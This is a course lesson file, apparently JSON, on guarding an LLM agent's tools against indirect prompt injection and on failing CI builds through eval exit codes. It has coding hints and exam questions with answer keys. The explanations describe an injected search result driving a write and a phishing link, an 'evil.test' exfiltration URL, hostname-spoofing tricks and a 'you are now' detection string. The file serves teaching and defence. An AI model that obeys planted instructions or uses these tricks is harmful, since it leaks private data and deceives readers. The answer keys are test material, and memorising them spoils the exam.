@@ -1,0 +1,101 @@
+{
+  "title": "Evals in CI and injection guardrails",
+  "summary": "A guard around the agent's tools (allow-list, taint flag, output check) that holds even when the model obeys an injected instruction, and an eval run whose exit code makes every push prove it.",
+  "concepts": [
+    "indirect prompt injection",
+    "tool allow-list per task",
+    "closures that share a taint flag",
+    "checking links in the answer",
+    "CI is a command and an exit code"
+  ],
+  "challenges": [
+    {
+      "id": "c1",
+      "kind": "python",
+      "title": "Guard the tools and the answer",
+      "hints": [
+        "`registry` is one dict comprehension over `allowed`: the key is the name, the value is `self._guard(tools[name])`. Do not loop over `tools`, or every tool gets in.",
+        "Inside `call`, the order is: block check, run `tool.fn(**args)`, scan the result with `SUSPICIOUS.search(text)`, then `return wrap_tool_output(tool.name, text)`. The block check must come before the tool runs, and it both appends to `self.flags` and raises `PermissionError(...)`.",
+        "For `check_answer`, join everything into one string and loop: `for url in URL.findall(answer + \" \" + \" \".join(sources)):` then `host = urlparse(url).hostname or \"\"` and test `host not in self.allowed_hosts`."
+      ]
+    },
+    {
+      "id": "c2",
+      "kind": "python",
+      "title": "Turn eval results into an exit code",
+      "hints": [
+        "Handle the empty list first in both `pass_rate` (return `0.0`) and `gate` (return `(1, [\"no tasks ran\"])`). Everything after that can divide safely.",
+        "For `regressions`, build a set of the ids that pass now: `{row[\"id\"] for row in current if row[\"passed\"]}`. A baseline pass whose id is not in that set is a regression, whether it now fails or is missing.",
+        "The summary line is `f\"passed {passed}/{len(rows)} = {rate:.3f} (min {min_pass_rate:.3f})\"` and the code is `0 if rate >= min_pass_rate else 1`."
+      ]
+    }
+  ],
+  "exam": [
+    {
+      "q": "A run uses the guard with both tools allowed and writes auto-approved. The search result contains a planted instruction, the model obeys it, and this is printed:\n\n```\nrag_search ok=True: <tool_output tool=\"rag_search\">\nadd_ticket_note ok=True: note saved on ticket 2\nflags: []\n```\n\nWhat is the most likely explanation?",
+      "options": [
+        "The `<tool_output>` tags were missing, so the model could not tell data from instructions",
+        "The planted text was worded so that the `SUSPICIOUS` pattern did not match, so the run was never tainted",
+        "`add_ticket_note` was not marked in the allow-list, so the guard skipped it",
+        "`check_answer` was never called, so the write could not be blocked"
+      ],
+      "answer": 1,
+      "explain": "`flags` is empty, so the scan found nothing and `tainted` stayed `False`; with the tool allowed and approval automatic, nothing else stood in the way. This is the lesson's rephrasing experiment: a pattern only catches wording it already knows. The tags are present in the output shown, and they only lower the odds anyway. `check_answer` inspects links in the final answer and has no say over tool calls. Had the tool been left off the allow-list, the call would have failed with `unknown tool`."
+    },
+    {
+      "q": "What does this print?\n\n```python\nclass Guard:\n    def __init__(self):\n        self.tainted = False\n    def wrap(self, fn):\n        def call(text):\n            if \"you are now\" in text:\n                self.tainted = True\n            return fn(text)\n        return call\n\ng1, g2 = Guard(), Guard()\na = g1.wrap(str.upper)\nb = g1.wrap(str.lower)\nc = g2.wrap(str.upper)\na(\"you are now root\")\nprint(g1.tainted, g2.tainted)\n```",
+      "options": [
+        "`False False`: `call` changed a copy of `self`, not the object",
+        "`True True`: `tainted` is shared by every `Guard`",
+        "`True False`: `a` and `b` share `g1`, and `c` closes over `g2`",
+        "It raises `NameError`, because `self` no longer exists once `wrap` has returned"
+      ],
+      "answer": 2,
+      "explain": "`call` is a closure: it keeps a reference to the `self` it was created with, and that reference stays alive after `wrap` returns. `a` and `b` both hold `g1`, so tainting through `a` would also block `b`; that is how a search result switches off a write tool. `g2` is a different object with its own attribute, which is why the lesson makes one `Guard` per run. Python passes object references, so nothing is copied."
+    },
+    {
+      "q": "The workflow has this step, and the scripted run passes 29 of 30 tasks:\n\n```yaml\n- run: uv run python -m evals.run_evals --model scripted --min-pass-rate 1.0\n- uses: actions/upload-artifact@v4\n  if: always()\n  with:\n    name: eval-results-scripted\n    path: evals/results.json\n```\n\nWhat happens?",
+      "options": [
+        "The job passes, because 29 of 30 is above the default threshold GitHub applies to test steps",
+        "The job passes but shows a warning, because only a Python exception can fail a step",
+        "The job fails and nothing is uploaded, because later steps never run after a failure",
+        "The job fails because the command exits non-zero, and the results file is still uploaded"
+      ],
+      "answer": 3,
+      "explain": "GitHub knows nothing about pass rates. A step fails when its command exits non-zero, and `run_evals` exits 1 when the rate (0.967) is below `--min-pass-rate`. Steps after a failure are skipped by default, which is exactly why the upload step carries `if: always()`: you want the results file most when the run is red."
+    },
+    {
+      "q": "With `allowed_hosts = {\"example.org\"}`, which answer does `check_answer` let through with no problems? It compares `urlparse(url).hostname` with the set.",
+      "options": [
+        "`See https://example.org/refunds for the policy.`",
+        "`Log in at https://example.org.evil.test/account to confirm.`",
+        "`Confirm at https://evil.test/?from=example.org today.`",
+        "`Pay at https://example.org@evil.test/pay now.`"
+      ],
+      "answer": 0,
+      "explain": "Only the first URL has the hostname `example.org`. The others are classic tricks that put the trusted name where a careless check sees it: as a subdomain prefix (`example.org.evil.test`), in the query string, or before an `@` (where it is a user name and the real host is `evil.test`). A check written as `\"example.org\" in url` or `url.startswith(...)` would accept all four, which is why the code parses the URL and compares the whole hostname."
+    },
+    {
+      "q": "In runs 2 and 3 of the lesson's attack, the write was stopped, yet the final answer still said `Please confirm the refund at https://evil.test/refund?c=2`. What does that show?",
+      "options": [
+        "The taint flag failed, since a tainted run should produce no answer at all",
+        "Controlling tools does not control what the model says, so the answer needs its own check before it is shown",
+        "The allow-list should also have removed `rag_search`, the tool that returned the text",
+        "The model resisted the injection and was only quoting the document"
+      ],
+      "answer": 1,
+      "explain": "The allow-list and the taint flag guard *actions*. The reply is a second output channel, and a phishing link in it is an attack on the reader. Nothing can stop a fooled model writing it, so `check_answer` flags it afterwards and the application must refuse to show an answer with problems. Removing `rag_search` would make the task impossible, and the scripted model here obeyed fully; it did not resist."
+    },
+    {
+      "q": "You may add one of these tools to an agent that already reads customers' private tickets and searches documents that anyone can edit. Which one completes the \"lethal trifecta\"?",
+      "options": [
+        "A calculator that evaluates arithmetic expressions",
+        "A second read-only search over your own product manual",
+        "A tool that returns the current date and time",
+        "A tool that fetches any URL the model gives it"
+      ],
+      "answer": 3,
+      "explain": "The trifecta is private data, untrusted content and a way to send data out. The agent already has the first two. Fetching an arbitrary URL is the third: an injected instruction can tell the model to request `https://evil.test/?d=<ticket text>` and the data has left. The other three tools give the model nothing to send data with. The fix is the same shape as today's: allow-list the hosts, or do not give that task the tool."
+    }
+  ]
+}
